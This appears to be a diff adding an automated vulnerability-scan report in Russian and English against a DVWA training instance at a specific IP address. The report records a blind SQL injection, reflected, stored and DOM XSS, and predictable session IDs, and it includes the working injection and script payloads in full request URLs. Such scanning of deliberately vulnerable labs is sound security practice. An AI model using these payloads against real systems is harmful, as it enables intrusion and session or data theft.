@@ -1,0 +1,35 @@
+DVWA PRESCAN level=medium target=http://194.247.183.45:8081 session=ses_dbebcc0deffe1uzENjYzbtSU4h
+MODULES 6, FINDINGS 5, REGISTERED 0
+
+FINDINGS
+  [high] sqli_blind: Слепая SQL-инъекция (boolean-based) в sqli_blind
+      endpoint: /vulnerabilities/sqli_blind/
+      note: id=1' AND '1'='1 → 'User ID exists'; id=1' AND '1'='2 → 'User ID is MISSING'.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/sqli_blind/?id=1%27+AND+%271%27%3D%271&Submit=Submit -> 200 (4561 Б), req=None
+  [medium] xss_reflected: Отражённый XSS в параметре name (DVWA xss_r)
+      endpoint: /vulnerabilities/xss_r/
+      note: Параметр name вернул тег без экранирования: <script>alert('DVWA_XSS_R')</script>.
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/xss_r/?name=%3Cscript%3Ealert%28%27DVWA_XSS_R%27%29%3C%2Fscript%3E -> 200 (4391 Б), req=None
+  [medium] xss_stored: Хранимый XSS в гостевой книге (DVWA xss_s)
+      endpoint: /vulnerabilities/xss_s/
+      note: Сообщение с тегом <script>alert('DVWA_XSS_S')</script> сохранено и выведено без экранирования.
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/xss_s/ -> 200 (5963 Б), req=None
+  [medium] xss_dom: DOM XSS через параметр default (DVWA xss_d)
+      endpoint: /vulnerabilities/xss_d/
+      note: Клиентский скрипт читает default= из location.href и вставляет его через document.write без экранирования (decodeURI(lang)).
+      evidence: GET http://194.247.183.45:8081/vulnerabilities/xss_d/?default=English -> 200 (4808 Б), req=None
+  [medium] weak_session_id: Предсказуемый идентификатор сессии (DVWA weak_id)
+      endpoint: /vulnerabilities/weak_id/
+      note: Три запроса подряд выдали dvwaSession=1, 2, 3 — последовательный счётчик.
+      evidence: POST http://194.247.183.45:8081/vulnerabilities/weak_id/ -> 200 (3511 Б), req=None
+
+CHECKS
+  {"module": "sqli_blind", "boolean_diff": true}
+  {"module": "xss_r", "reflected": true, "baseline_clean": true}
+  {"module": "xss_s", "stored": true}
+  {"module": "xss_d", "dom_sink": true}
+  {"module": "weak_id", "ids": ["1", "2", "3"], "sequential": true, "md5_timestamp": false}
+  {"module": "captcha", "checked": false, "reason": "reCAPTCHA keys are empty in config/config.inc.php"}
+
+REGISTRATION_PAYLOAD
+[]
